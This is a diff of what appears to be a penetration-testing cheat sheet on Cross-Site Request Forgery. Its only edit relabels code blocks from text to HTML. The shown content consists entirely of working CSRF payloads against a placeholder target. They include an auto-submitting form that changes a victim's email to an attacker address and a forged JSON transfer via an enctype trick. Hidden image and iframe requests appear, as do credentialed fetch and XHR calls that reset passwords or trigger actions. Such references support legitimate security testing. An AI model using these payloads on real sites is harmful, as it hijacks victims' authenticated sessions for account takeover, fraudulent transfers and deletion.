@@ -40,25 +40,25 @@ Cross-Site Request Forgery makes a browser send a state-changing request using a
 <summary>Auto-Submit Forms</summary>
 
 {% code title="Auto-submit hidden form" overflow="wrap" %}
-```text
+```html
 <form action="https://TARGET/change-email" method="POST"><input type="hidden" name="email" value="attacker@evil.com"/></form><script>document.forms[0].submit();</script>
 ```
 {% endcode %}
 
 {% code title="JSON body via form enctype trick" overflow="wrap" %}
-```text
+```html
 <form action="https://TARGET/transfer" method="POST" enctype="text/plain"><input name='{"amount":1000,"to":"attacker","ignore":"'value='"}'/></form><script>document.forms[0].submit();</script>
 ```
 {% endcode %}
 
 {% code title="GET-based CSRF via image tag" overflow="wrap" %}
-```text
+```html
 <img src="https://TARGET/delete?id=1" style="display:none">
 ```
 {% endcode %}
 
 {% code title="GET-based CSRF via iframe" overflow="wrap" %}
-```text
+```html
 <iframe src="https://TARGET/action?param=value" style="display:none"></iframe>
 ```
 {% endcode %}
@@ -70,19 +70,19 @@ Cross-Site Request Forgery makes a browser send a state-changing request using a
 <summary>XHR / Fetch CSRF</summary>
 
 {% code title="Fetch API CSRF with credentials" overflow="wrap" %}
-```text
+```html
 <script>fetch("https://TARGET/api/change-password",{method:"POST",credentials:"include",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:"password=hacked"})</script>
 ```
 {% endcode %}
 
 {% code title="XHR CSRF with credentials" overflow="wrap" %}
-```text
+```html
 <script>var x=new XMLHttpRequest();x.open("POST","https://TARGET/api/action");x.withCredentials=true;x.setRequestHeader("Content-Type","application/x-www-form-urlencoded");x.send("param=value");</script>
 ```
 {% endcode %}
 
 {% code title="JSON CSRF via fetch (needs permissive CORS)" overflow="wrap" %}
-```text
+```html
 <script>fetch("https://TARGET/api/action",{method:"POST",credentials:"include",headers:{"Content-Type":"application/json"},body:JSON.stringify({key:"value"})})</script>
 ```
 {% endcode %}
